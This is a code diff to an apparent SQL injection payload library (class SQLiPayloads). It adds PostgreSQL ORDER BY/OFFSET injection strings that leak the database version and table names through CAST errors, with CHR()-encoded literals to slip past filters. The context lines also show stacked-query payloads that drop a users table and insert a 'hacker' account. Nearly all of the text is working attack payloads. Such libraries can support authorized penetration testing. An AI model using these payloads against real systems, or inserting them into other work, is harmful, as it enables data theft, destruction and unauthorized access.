@@ -105,6 +105,16 @@ class SQLiPayloads:
         "' OR 1 GROUP BY CONCAT_WS(0x3a,version(),floor(rand()*2)) HAVING MIN(0)--",
     ]
 
+    POSTGRES_ORDER_BY = [
+    "ASC OFFSET 0",
+
+    "ASC OFFSET CAST((SELECT version()) AS INTEGER)",
+
+    "ASC OFFSET CAST((SELECT CHR(116)||CHR(101)||CHR(115)||CHR(116)||CHR(49)||CHR(50)||CHR(51)) AS INTEGER)",
+
+    "ASC OFFSET CAST((SELECT table_name FROM information_schema.tables WHERE table_schema=CHR(112)||CHR(117)||CHR(98)||CHR(108)||CHR(105)||CHR(99) LIMIT 1) AS INTEGER)",
+    ]
+
     STACKED_QUERIES = [
         "'; DROP TABLE users--",
         "'; INSERT INTO users VALUES('hacker','password')--",
